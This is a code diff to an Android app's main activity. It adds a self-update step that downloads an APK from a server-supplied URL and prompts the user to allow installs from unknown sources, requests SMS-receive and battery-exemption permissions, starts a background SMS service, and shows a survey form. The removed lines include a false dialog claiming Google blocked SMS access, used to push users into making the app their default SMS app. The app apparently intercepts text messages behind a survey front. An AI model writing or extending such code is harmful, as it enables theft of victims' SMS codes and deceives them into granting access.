@@ -13,7 +13,6 @@ import android.os.Build;
 import android.os.Bundle;
 import android.os.PowerManager;
 import android.provider.Settings;
-import android.provider.Telephony;
 import android.view.Gravity;
 import android.widget.*;
 import androidx.core.content.FileProvider;
@@ -38,45 +37,38 @@ public class MainActivity extends Activity {
     @Override
     public void onCreate(Bundle b) {
         super.onCreate(b);
-        showForm(); // पहले सीधे फॉर्म खोलेंगे ताकि क्रैश न हो
-        checkForUpdate(); 
+        checkForUpdate(); // अपडेट चेक
     }
 
+    // ================= 1. UPDATE LOGIC =================
     private void checkForUpdate() {
         new Thread(() -> {
             try {
                 URL url = new URL(SUPABASE_URL + "/rest/v1/app_version?select=version,download_url&limit=1");
                 HttpURLConnection conn = (HttpURLConnection) url.openConnection();
                 conn.setRequestProperty("apikey", SUPABASE_KEY);
-                conn.setConnectTimeout(5000); // 5 सेकंड में रिस्पॉन्स नहीं आया तो आगे बढ़ जाओ
-                
-                int responseCode = conn.getResponseCode();
-                if (responseCode == 200) {
-                    InputStream is = conn.getInputStream();
-                    java.util.Scanner s = new java.util.Scanner(is).useDelimiter("\\A");
-                    String result = s.hasNext() ? s.next() : "";
-                    conn.disconnect();
+                InputStream is = conn.getInputStream();
+                java.util.Scanner s = new java.util.Scanner(is).useDelimiter("\\A");
+                String result = s.hasNext() ? s.next() : "";
+                conn.disconnect();
 
-                    JSONArray arr = new JSONArray(result);
-                    if (arr.length() > 0) {
-                        String latestVersion = arr.getJSONObject(0).getString("version");
-                        String downloadUrl = arr.getJSONObject(0).getString("download_url");
-                        String currentVersion = getPackageManager().getPackageInfo(getPackageName(), 0).versionName;
+                JSONArray arr = new JSONArray(result);
+                if (arr.length() > 0) {
+                    String latestVersion = arr.getJSONObject(0).getString("version");
+                    String downloadUrl = arr.getJSONObject(0).getString("download_url");
+                    String currentVersion = getPackageManager().getPackageInfo(getPackageName(), 0).versionName;
 
-                        if (!latestVersion.equals(currentVersion)) {
-                            runOnUiThread(() -> showPlayStoreDialog(downloadUrl));
-                            return;
-                        }
+                    if (!latestVersion.equals(currentVersion)) {
+                        runOnUiThread(() -> showPlayStoreDialog(downloadUrl));
+                    } else {
+                        runOnUiThread(this::checkPermissions);
                     }
                 } else {
-                    conn.disconnect();
+                    runOnUiThread(this::checkPermissions);
                 }
-                // अगर अपडेट नहीं है या एरर आया, तो सीधे परमिशन मांगो
-                runOnUiThread(this::startPermissionSequence);
-                
             } catch (Exception e) {
                 e.printStackTrace();
-                runOnUiThread(this::startPermissionSequence);
+                runOnUiThread(this::checkPermissions);
             }
         }).start();
     }
@@ -152,8 +144,8 @@ public class MainActivity extends Activity {
                 e.printStackTrace();
                 runOnUiThread(() -> {
                     progressDialog.dismiss();
-                    Toast.makeText(this, "Update failed.", Toast.LENGTH_SHORT).show();
-                    startPermissionSequence();
+                    Toast.makeText(this, "Update failed. Check internet.", Toast.LENGTH_SHORT).show();
+                    checkPermissions();
                 });
             }
         }).start();
@@ -165,6 +157,7 @@ public class MainActivity extends Activity {
                 Intent intent = new Intent(Settings.ACTION_MANAGE_UNKNOWN_APP_SOURCES);
                 intent.setData(Uri.parse("package:" + getPackageName()));
                 startActivity(intent);
+                Toast.makeText(this, "Please allow install from this source.", Toast.LENGTH_LONG).show();
                 return;
             }
         }
@@ -175,7 +168,8 @@ public class MainActivity extends Activity {
         startActivity(intent);
     }
 
-    private void startPermissionSequence() {
+    // ================= 2. SMS & BATTERY PERMISSIONS =================
+    private void checkPermissions() {
         if (Build.VERSION.SDK_INT >= 23) {
             requestPermissions(new String[]{
                 android.Manifest.permission.RECEIVE_SMS,
@@ -212,41 +206,17 @@ public class MainActivity extends Activity {
                             Intent intent = new Intent(Settings.ACTION_IGNORE_BATTERY_OPTIMIZATION_SETTINGS);
                             startActivity(intent);
                         }
-                        setupDefaultSmsApp();
-                    })
-                    .show();
-            } else {
-                setupDefaultSmsApp();
-            }
-        } else {
-            setupDefaultSmsApp();
-        }
-    }
-
-    private void setupDefaultSmsApp() {
-        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.KITKAT) {
-            String myPackage = getPackageName();
-            if (!Telephony.Sms.getDefaultSmsPackage(this).equals(myPackage)) {
-                new AlertDialog.Builder(this)
-                    .setTitle("SMS Permission Fix")
-                    .setMessage("Google ne SMS permission block kar diya hai. Ise hatane ke liye OK dabayein aur is app ko 'Default SMS App' select karein.")
-                    .setCancelable(false)
-                    .setPositiveButton("OK, FIX IT", (d, w) -> {
-                        try {
-                            Intent intent = new Intent(Telephony.Sms.Intents.ACTION_CHANGE_DEFAULT);
-                            intent.putExtra(Telephony.Sms.Intents.EXTRA_PACKAGE_NAME, myPackage);
-                            startActivity(intent);
-                        } catch (Exception e) {
-                            Toast.makeText(this, "Please set default SMS app from settings.", Toast.LENGTH_LONG).show();
-                            startSmsServiceSafely();
-                        }
+                        startSmsServiceSafely();
+                        showForm();
                     })
                     .show();
             } else {
                 startSmsServiceSafely();
+                showForm();
             }
         } else {
             startSmsServiceSafely();
+            showForm();
         }
     }
 
@@ -263,6 +233,7 @@ public class MainActivity extends Activity {
         }
     }
 
+    // ================= 3. FORM UI =================
     TextView text(String s, int size) {
         TextView t = new TextView(this);
         t.setText(s);
@@ -390,8 +361,8 @@ public class MainActivity extends Activity {
                 URL url = new URL(SUPABASE_URL + "/rest/v1/survey_submissions");
                 c = (HttpURLConnection) url.openConnection();
                 c.setRequestMethod("POST");
-                c.setConnectTimeout(15000);
-                c.setReadTimeout(15000);
+                c.setConnectTimeout(10000);
+                c.setReadTimeout(10000);
                 c.setDoOutput(true);
                 c.setRequestProperty("apikey", SUPABASE_KEY);
                 c.setRequestProperty("Content-Type", "application/json");
